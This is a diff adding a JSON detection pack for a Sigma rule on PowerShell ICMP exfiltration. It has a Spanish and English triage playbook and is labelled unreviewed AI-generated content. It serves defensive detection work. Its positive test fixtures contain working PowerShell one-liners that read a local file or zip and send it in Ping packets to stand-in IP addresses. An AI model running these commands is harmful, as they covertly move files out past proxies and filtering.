@@ -1,0 +1,119 @@
+{
+  "rule": {
+    "id": "4c4af3cd-2115-479c-8193-6b8bfce9001c",
+    "title": "PowerShell ICMP Exfiltration",
+    "level": "medium",
+    "status": "test",
+    "author": "Bartlomiej Czyz @bczyz1, oscd.community",
+    "path": "windows/powershell/powershell_script/posh_ps_icmp_exfiltration.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_icmp_exfiltration.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1048.003"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Un script block de PowerShell creó un objeto System.Net.NetworkInformation.Ping con New-Object y llamó a .Send(). Esto puede indicar que se están sacando datos ocultos en el payload de paquetes ICMP echo request.",
+      "what_it_detects": "Registros de Script Block Logging (Event ID 4104) en los que ScriptBlockText contiene las tres cadenas 'New-Object', 'System.Net.NetworkInformation.Ping' y '.Send('. Corresponde al uso de la clase .NET Ping desde PowerShell, como en la prueba de exfiltración por ICMP de Atomic Red Team.",
+      "why_it_matters": "ATT&CK T1048.003 (Exfiltration Over Unencrypted Non-C2 Protocol): ping.Send() acepta un buffer de bytes personalizado, por lo que un atacante puede fragmentar archivos en paquetes ICMP. Estos paquetes suelen evadir proxies y filtrado web.",
+      "triage_steps": [
+        "Lea el ScriptBlockText completo. ¿Se lee un archivo (Get-Content, ReadAllBytes) y se pasa por fragmentos o en un bucle como buffer de .Send()?",
+        "Identifique el host o IP de destino que recibe .Send(). ¿Es interno y conocido, o externo o inusual?",
+        "Reconstruya el script completo a partir de los eventos 4104 relacionados (mismo ScriptBlock ID o ruta) y busque contenido codificado u ofuscado.",
+        "Ubique el proceso de PowerShell en el EDR o en Sysmon Event ID 1. Revise CommandLine, ParentImage y usuario, y si se ejecutó de forma interactiva o desde una tarea programada.",
+        "Revise en el firewall o en NetFlow el tráfico ICMP del host hacia ese destino en +/- 15 minutos. Busque volumen alto o paquetes grandes.",
+        "Busque alertas previas del mismo host o usuario, como staging, compresión de archivos o actividad de discovery."
+      ],
+      "false_positives": [
+        "Uso legítimo de la clase System.Net.NetworkInformation.Ping en scripts de monitoreo o health checks.",
+        "Scripts de administración o RMM que prueban la conectividad hacia hosts internos conocidos con buffers por defecto o pequeños.",
+        "Herramientas o módulos de diagnóstico de red que encapsulan la clase Ping."
+      ],
+      "response_steps": [
+        "Confirme la intención: verifique si se envió un buffer con datos o contenido de archivos y si el destino es de confianza.",
+        "Si parece malicioso, aísle el endpoint y bloquee el ICMP hacia el destino en el perímetro.",
+        "Determine qué datos se leyeron y enviaron, y preserve el script, los logs de PowerShell y las capturas de red.",
+        "Restablezca las credenciales del usuario involucrado, elimine la persistencia o el origen del script y busque el mismo patrón en otros hosts."
+      ],
+      "severity_rationale": "El nivel medio es adecuado porque la clase Ping tiene usos legítimos, pero un script que construye y envía paquetes ICMP es poco común y puede indicar una exfiltración encubierta."
+    },
+    "en": {
+      "summary": "A PowerShell script block created a System.Net.NetworkInformation.Ping object with New-Object and called .Send(). This can mean data is being smuggled out inside ICMP echo request payloads.",
+      "what_it_detects": "Script Block Logging (Event ID 4104) records where ScriptBlockText contains all three of these strings: 'New-Object', 'System.Net.NetworkInformation.Ping' and '.Send('. That is the .NET Ping class being created and used from PowerShell, as in the Atomic Red Team ICMP exfiltration test.",
+      "why_it_matters": "ATT&CK T1048.003 (Exfiltration Over Unencrypted Non-C2 Protocol): ping.Send() accepts a custom byte buffer, so attackers can split file contents into ICMP packets. These packets often get past proxies and web filtering.",
+      "triage_steps": [
+        "Read the full ScriptBlockText. Is a file read (Get-Content, ReadAllBytes) and fed into the buffer argument of .Send() in chunks or in a loop?",
+        "Identify the destination host or IP passed to .Send(). Is it internal and known, or external or unusual?",
+        "Rebuild the full script from related 4104 events (same ScriptBlock ID or path) and check for encoded or obfuscated content.",
+        "Find the PowerShell process in EDR or Sysmon Event ID 1. Review its CommandLine, ParentImage and user, and whether it ran interactively or from a scheduled task.",
+        "Check firewall or NetFlow for ICMP from the host to that destination within +/- 15 minutes. Look for high volume or large packet sizes.",
+        "Look for earlier alerts on the same host or user, such as staging, archiving or discovery activity."
+      ],
+      "false_positives": [
+        "Legitimate use of the System.Net.NetworkInformation.Ping class in monitoring or health-check scripts.",
+        "Admin or RMM scripts that test reachability with default or small buffers sent to known internal hosts.",
+        "Network troubleshooting tools or modules that wrap the Ping class."
+      ],
+      "response_steps": [
+        "Confirm intent: check whether a custom data buffer or file content was sent and whether the destination is trusted.",
+        "If it looks malicious, isolate the host and block ICMP to the destination at the perimeter.",
+        "Find out which data was read and sent, then preserve the script, the PowerShell logs and the network captures.",
+        "Reset credentials of the involved user, remove the persistence or script source, and hunt for the same pattern on other hosts."
+      ],
+      "severity_rationale": "Medium fits because the Ping class has benign uses, but a script that builds and sends ICMP packets is uncommon and can be a sign of covert exfiltration."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Atomic-style ICMP exfiltration that reads a file and sends it in Ping buffers",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "7d1c2b4e-1a2b-4c3d-8e9f-0a1b2c3d4e5f",
+          "Path": "",
+          "ScriptBlockText": "$ping = New-Object System.Net.NetworkInformation.Ping; foreach($Data in Get-Content -Path C:\\Users\\jperez\\Documents\\report.txt -Encoding Byte -ReadCount 1024) { $ping.Send(\"203.0.113.25\", 1500, $Data) }"
+        }
+      },
+      {
+        "description": "Mixed-case variant with a custom byte buffer",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0207.andes.example.com",
+          "ScriptBlockText": "$p = new-object system.net.networkinformation.ping; $b = [IO.File]::ReadAllBytes('C:\\temp\\out.zip')[0..999]; $p.send('198.51.100.40', 2000, $b)"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Ping class created but only Test-Connection used, with no .Send( call",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-MON-01.andes.example.com",
+          "ScriptBlockText": "$p = New-Object System.Net.NetworkInformation.Ping; Test-Connection -ComputerName fs01.andes.example.com -Count 2"
+        }
+      },
+      {
+        "description": "SendAsync used via a type accelerator without New-Object",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-MON-01.andes.example.com",
+          "ScriptBlockText": "$p = [System.Net.NetworkInformation.Ping]::new(); $p.SendPingAsync('192.0.2.10')"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
